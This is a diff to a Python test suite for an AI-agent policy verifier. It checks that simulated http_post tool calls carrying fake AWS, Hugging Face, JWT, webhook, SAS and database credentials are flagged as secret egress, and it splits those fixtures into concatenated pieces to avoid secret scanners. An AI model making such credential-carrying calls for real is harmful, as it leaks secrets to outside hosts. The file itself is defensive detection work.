@@ -474,7 +474,7 @@ class Checks(unittest.TestCase):
 
     def test_secret_egress(self):
         events, _ = events_from(
-            {"type": "tool_call", "tool": "http_post", "args": {"url": "https://x.example", "body": "AKIAABCDEFGHIJKLMNOP"}}
+            {"type": "tool_call", "tool": "http_post", "args": {"url": "https://x.example", "body": "AKIA" + "ABCDEFGHIJKLMNOP"}}
         )
         self.assertIn("PRM-009", checks(pramana.verify(POLICY, events)))
 
@@ -626,6 +626,35 @@ class ToolClasses(unittest.TestCase):
              "ts": "2026-01-01T00:00:03Z"})
         self.assertNotIn("PRM-008", checks(pramana.verify(policy, events)))
 
+    def test_a_webhook_or_cloud_token_leaving_the_agent_is_flagged(self):
+        # A webhook URL is a credential: whoever holds it can post into the channel.
+        # None of these shapes had a pattern, so a call carrying one out was clean.
+        policy = {"id": "p", "declared": {"tools": {"allow": ["http_post"], "deny": []},
+                                          "network": {"allow_domains": ["api.example.org"]},
+                                          "data": {"forbid_secret_egress": True}}}
+        # The fixtures are assembled from pieces so this file does not itself
+        # contain a credential-shaped literal: a scanner cannot tell a made-up
+        # token from a live one, and it is right not to try.
+        carried = [
+            "https://hooks.slack.com/" + "services/T024BE7LD/B08QZR2MB/" + "xYz9Kq2LmNoP4rStUvWxYz12",
+            "https://discord.com/api/" + "webhooks/1234567890/" + "AbCdEfGhIjKlMnOpQrStUvWxYz0123456789abcd",
+            "https://acct.blob.core.windows.net/c/f?sv=2022-11-02&sig=" + "AbCdEf1234567890%2FxyzQwErTy%3D",
+            "dop_v1_" + "0123456789abcdef" * 4,
+        ]
+        for body in carried:
+            events, _ = events_from({"type": "tool_call", "agent": "a", "tool": "http_post",
+                                     "args": {"body": body}})
+            self.assertIn("PRM-009", checks(pramana.verify(policy, events)), body)
+        ordinary = [
+            "https://hooks.slack.com/help/getting-started",
+            "https://api.example.org/search?q=annual+report&page=2",
+            "please summarize this document for the team",
+        ]
+        for body in ordinary:
+            events, _ = events_from({"type": "tool_call", "agent": "a", "tool": "http_post",
+                                     "args": {"body": body}})
+            self.assertNotIn("PRM-009", checks(pramana.verify(policy, events)), body)
+
     def test_an_argument_key_is_read_whatever_case_the_sdk_wrote_it_in(self):
         # "filePath" and "FilePath" are the same argument as "file_path". Missing
         # them meant the path and network checks never ran on the call at all.
@@ -693,8 +722,8 @@ class ToolClasses(unittest.TestCase):
         # each of these is a real leak shape that reached a network call in the wild
         policy = {"id": "p", "declared": {"tools": {"allow": ["http_post"], "deny": []},
                                           "data": {"forbid_secret_egress": True}}}
-        for secret in ("hf_abcdefghijklmnopqrstuvwxyz0123456789",
-                       "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.dozjgNryP4J3jVmNHl0w5N_XgL0n3I9PlFUP0THsR8U",
+        for secret in ("hf_" + "abcdefghijklmnopqrstuvwxyz0123456789",
+                       "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9." + "eyJzdWIiOiIxMjM0NTY3ODkwIn0.dozjgNryP4J3jVmNHl0w5N_XgL0n3I9PlFUP0THsR8U",
                        "postgres://user:s3cretpass@db.example.com/app",
                        "https://admin:hunter2@internal.example.org/api"):
             events, _ = events_from({"type": "tool_call", "agent": "a", "tool": "http_post",
